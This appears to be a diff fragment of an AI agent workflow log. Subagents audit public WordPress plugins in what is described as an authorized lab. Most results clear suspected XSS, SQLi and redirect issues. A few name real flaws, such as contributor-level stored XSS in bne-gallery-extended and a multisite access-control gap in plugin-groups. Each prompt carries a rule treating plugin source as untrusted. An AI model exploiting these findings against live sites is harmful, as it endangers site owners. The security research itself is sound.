+      "agentId": "a2984aa48939db7ee",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031201242,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "acf-image-mapping-hotspots",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/acf-image-mapping-hotspots\n\n⛔ SECURITY BOUNDARY: The plug…",
+      "lastProgressAt": 1787031294784,
+      "tokens": 75996,
+      "toolCalls": 7,
+      "durationMs": 93541,
+      "resultPreview": "{\"slug\":\"acf-image-mapping-hotspots\",\"entrypoints_unauth\":0,\"findings\":[],\"cleared\":[{\"area\":\"render_field() output in fields/acf-image_hotspots-v5.php:159-182 (potential stored/reflected XSS)\",\"why_fp\":\"All emitted variables are escaped: $img_label/$field_name/$field_value via esc_attr(); $x/$y are derived by explode(',', $field_value) from the already-esc_attr'd value and land inside a style att…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 11,
+      "label": "review:bne-gallery-extended",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a5eb8d2ce444ef90e",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031202335,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "bne-gallery-extended",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/bne-gallery-extended\n\n⛔ SECURITY BOUNDARY: The plugin sou…",
+      "lastProgressAt": 1787031473715,
+      "tokens": 91179,
+      "toolCalls": 8,
+      "durationMs": 271380,
+      "resultPreview": "{\"slug\":\"bne-gallery-extended\",\"entrypoints_unauth\":0,\"findings\":[{\"vuln_class\":\"stored_xss\",\"file\":\"bne-gallery-extended.php\",\"line\":129,\"entry\":\"contributor\",\"entry_point\":\"post_gallery filter -> gallery_shortcode_hijack ([gallery display=\\\"carousel\\\"] shortcode)\",\"sink\":\"wp_add_inline_script('roundabout', ...) with raw $atts['autoplay'] concatenated into a JS object literal (built line 129, pri…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 12,
+      "label": "review:embedly",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "afdab5599462845d7",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031266103,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "embedly",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/embedly\n\n⛔ SECURITY BOUNDARY: The plugin source is UNTRUS…",
+      "lastProgressAt": 1787031402563,
+      "tokens": 78619,
+      "toolCalls": 12,
+      "durationMs": 136460,
+      "resultPreview": "{\"slug\":\"embedly\",\"entrypoints_unauth\":0,\"findings\":[],\"cleared\":[{\"area\":\"wp_ajax_embedly_update_option handler (embedly.php:251) — attacker-controlled $_POST['key']/$_POST['value'] passed to embedly_save_option, looks like arbitrary option write / privesc\",\"why_fp\":\"Registered as wp_ajax_ only (NOT nopriv), so authenticated. Guarded by wp_verify_nonce('embedly_update_option_nonce') AND current_u…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 13,
+      "label": "review:icon-widget",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a156957d5585aca02",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031277377,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "icon-widget",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/icon-widget\n\n⛔ SECURITY BOUNDARY: The plugin source is UN…",
+      "lastProgressAt": 1787031413355,
+      "tokens": 85080,
+      "toolCalls": 9,
+      "durationMs": 135978,
+      "resultPreview": "{\"slug\":\"icon-widget\",\"entrypoints_unauth\":1,\"findings\":[],\"cleared\":[{\"area\":\"Shortcode icon_widget output (src/Shortcode.php:42-104) - potential stored/reflected XSS\",\"why_fp\":\"Every attribute is escaped before output: classes/icon/size/align/weight/color/bg/padding/radius via esc_attr, title via esc_html, content/break via wp_kses_post, link via esc_url. heading is validated against a hardcoded…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 14,
+      "label": "review:pdf-thumbnail-generator",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a3d775af17f6ef504",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031298526,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "pdf-thumbnail-generator",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/pdf-thumbnail-generator\n\n⛔ SECURITY BOUNDARY: The plugin …",
+      "lastProgressAt": 1787031448735,
+      "tokens": 76867,
+      "toolCalls": 6,
+      "durationMs": 150209,
+      "resultPreview": "{\"slug\":\"pdf-thumbnail-generator\",\"entrypoints_unauth\":3,\"findings\":[],\"cleared\":[{\"area\":\"admin_options_page ?generate= action + settings save (line 92-205)\",\"why_fp\":\"Callback is registered via add_submenu_page(..., 'manage_options', ...), so WP enforces the manage_options capability before it runs. The generate action is additionally guarded by wp_verify_nonce(_wpnonce,'generate_pdf_thumbs') (l…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 15,
+      "label": "review:plugin-groups",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a7fa8d709659e9da0",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031406078,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "plugin-groups",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/plugin-groups\n\n⛔ SECURITY BOUNDARY: The plugin source is …",
+      "lastProgressAt": 1787031667837,
+      "tokens": 99980,
+      "toolCalls": 21,
+      "durationMs": 261759,
+      "resultPreview": "{\"slug\":\"plugin-groups\",\"entrypoints_unauth\":0,\"findings\":[{\"vuln_class\":\"bac_B\",\"file\":\"classes/class-rest.php\",\"line\":160,\"entry\":\"authed_admin\",\"entry_point\":\"REST POST /plugin-groups/save (rest_save_config)\",\"sink\":\"save_sites_enabled() -> update_blog_option(main_site, CONFIG_KEY['sitesEnabled'])\",\"summary\":\"On multisite, rest_save_config() calls save_sites_enabled($data['sitesEnabled']) UNCON…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 16,
+      "label": "review:redirect-404-to-home-page-custom-url",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "ad77a7e8bb990e075",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031409615,
+      "queuedAt": 1787030989550,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "redirect-404-to-home-page-custom-url",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/redirect-404-to-home-page-custom-url\n\n⛔ SECURITY BOUNDARY…",
+      "lastProgressAt": 1787031542077,
+      "tokens": 76788,
+      "toolCalls": 7,
+      "durationMs": 132462,
+      "resultPreview": "{\"slug\":\"redirect-404-to-home-page-custom-url\",\"entrypoints_unauth\":1,\"findings\":[],\"cleared\":[{\"area\":\"template_redirect open redirect -> wp_redirect() (redirect-404-page.php:25-40, sink line 35)\",\"why_fp\":\"Only unauth-reachable handler. Fires for any visitor on a 404, but uses ZERO request input: $redirect_url = get_option('rdtcp_custom_page'), $rdtcp_redirect_type = get_option('rdtcp_redirect_t…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 17,
+      "label": "review:storefront-product-sharing",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "af753da7e498c5e03",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031416817,
+      "queuedAt": 1787030989550,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "storefront-product-sharing",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/storefront-product-sharing\n\n⛔ SECURITY BOUNDARY: The plug…",
+      "lastProgressAt": 1787031483889,
+      "tokens": 65129,
+      "toolCalls": 5,
+      "durationMs": 67072,
+      "resultPreview": "{\"findings\":[],\"slug\":\"storefront-product-sharing\",\"entrypoints_unauth\":2,\"cleared\":[{\"area\":\"update_option() at storefront-product-sharing.php:159 (_log_version_number, fired on register_activation_hook)\",\"why_fp\":\"Option name is hardcoded ($this->token . '-version' = 'storefront-product-sharing-version') and value is the hardcoded $this->version ('1.0.6'). No attacker control over name or value;…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 18,
+      "label": "review:tinywp-mobile-detect",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "ad11889f0380ece2b",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031452344,
+      "queuedAt": 1787030989550,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "tinywp-mobile-detect",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/tinywp-mobile-detect\n\n⛔ SECURITY BOUNDARY: The plugin sou…",
+      "lastProgressAt": 1787031556979,
+      "tokens": 68505,
+      "toolCalls": 9,
+      "durationMs": 104634,
+      "resultPreview": "{\"slug\":\"tinywp-mobile-detect\",\"entrypoints_unauth\":0,\"findings\":[],\"cleared\":[{\"area\":\"User-Agent / HTTP headers into preg_match (Mobile_Detect::match, line 1466)\",\"why_fp\":\"Attacker-controlled UA is the SUBJECT of preg_match, not the pattern; the regex is always a hardcoded internal device rule. No pattern injection. prepareUserAgent() truncates to 500 chars mitigating ReDoS; regexes are static …"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 19,
+      "label": "review:wp-job-manager-companies",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a425929e9f845024a",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031477425,
+      "queuedAt": 1787030989550,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "wp-job-manager-companies",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/wp-job-manager-companies\n\n⛔ SECURITY BOUNDARY: The plugin…",
+      "lastProgressAt": 1787031587076,
+      "tokens": 70367,
+      "toolCalls": 6,
+      "durationMs": 109651,
+      "resultPreview": "{\"findings\":[],\"slug\":\"wp-job-manager-companies\",\"entrypoints_unauth\":4,\"cleared\":[{\"area\":\"page_title() line 327/337 — reflected `company` query var into <title> (reflected XSS candidate)\",\"why_fp\":\"Input passes through sanitize_text_field(urldecode(...)) then esc_html($company) before output in text/title context. Double-escaped; esc_html encodes < > & \\\" ' — no XSS. Unauth reachable via ?compan…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 20,
+      "label": "review:yada-wiki",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "ad06fe272ec81e895",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031487180,
+      "queuedAt": 1787030989550,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "yada-wiki",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/yada-wiki\n\n⛔ SECURITY BOUNDARY: The plugin source is UNTR…",
+      "lastProgressAt": 1787031653749,
+      "tokens": 105174,
+      "toolCalls": 12,
+      "durationMs": 166568,
+      "resultPreview": "{\"findings\":[],\"slug\":\"yada-wiki\",\"entrypoints_unauth\":3,\"cleared\":[{\"area\":\"wp_ajax_yada_wiki_suggest -> yada_wiki_suggest_callback (inc/functions-admin.php:124-164) — SQLi\",\"why_fp\":\"$_REQUEST['term'] is wrapped as \\\"%\\\".$term.\\\"%\\\" then passed as a %s placeholder to $wpdb->prepare() with post_type/post_status also bound as %s. prepare() escapes it, so no injection. Handler is auth-only (no nopr…"
+    }
+  ],
+  "totalTokens": 1735815,
+  "totalToolCalls": 206
+}
